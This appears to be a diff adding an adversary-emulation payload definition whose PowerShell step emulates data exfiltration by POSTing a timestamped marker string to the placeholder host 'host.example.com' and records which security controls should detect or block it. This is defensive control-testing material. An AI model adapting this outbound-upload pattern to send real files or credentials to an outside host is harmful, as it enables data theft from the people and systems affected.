@@ -1,0 +1,40 @@
+{
+  "command_content": "$ErrorActionPreference = 'Continue'\n$ProgressPreference = 'SilentlyContinue'\n$marker = 'STAGED-UPLOAD-MARKER-' + (Get-Date -Format 'yyyyMMddHHmmss')\n$uri = 'https://host.example.com/'\n$code = 'no_response'\ntry {\n  $r = Invoke-WebRequest -Uri $uri -Method POST -Body $marker -ContentType 'text/plain' -TimeoutSec 10 -UseBasicParsing -ErrorAction Stop\n  $code = [string]$r.StatusCode\n} catch {\n  $code = 'failed'\n  try {\n    if ($_.Exception.Response -and $_.Exception.Response.StatusCode) { $code = [string][int]$_.Exception.Response.StatusCode }\n  } catch {\n    $code = 'failed'\n  }\n}\nWrite-Output ('UPLOAD_MARKER=' + $marker)\nWrite-Output ('UPLOAD_DESTINATION=' + $uri)\nWrite-Output ('UPLOAD_STATUS=' + $code + ' bytes_sent=' + $marker.Length)\nexit 0",
+  "command_executor": "psh",
+  "payload_attack_patterns": [
+    "T1567.002"
+  ],
+  "payload_cleanup_command": "$ErrorActionPreference = 'SilentlyContinue'\nWrite-Output 'residual artifacts: 0'\nexit 0",
+  "payload_cleanup_executor": "psh",
+  "payload_description": "Emulates the final stage of a data-theft chain, where a staged archive is pushed to remote storage with a legitimate transfer utility. The step builds a marker string in the command itself (a constant token plus a timestamp) and issues one outbound HTTPS POST carrying that marker as a text/plain body, with a ten-second timeout and no retry. Any HTTP status or network failure is caught and reported in the output, and the step exits 0 in every branch. It prints three status lines: UPLOAD_MARKER, UPLOAD_DESTINATION and UPLOAD_STATUS with the byte count sent. The destination is a published example host, so the request ordinarily fails and UPLOAD_STATUS reports failed; the outbound connection attempt is what a control observes. The cleanup prints the residual artifact count and exits 0.",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "NDR",
+      "SIEM",
+      "XDR"
+    ],
+    "PREVENTION": [
+      "EDR",
+      "NDR"
+    ]
+  },
+  "payload_external_id": "06da116e-6b1c-59ef-a996-d94958603df3",
+  "payload_name": "Staged archive upload marker",
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
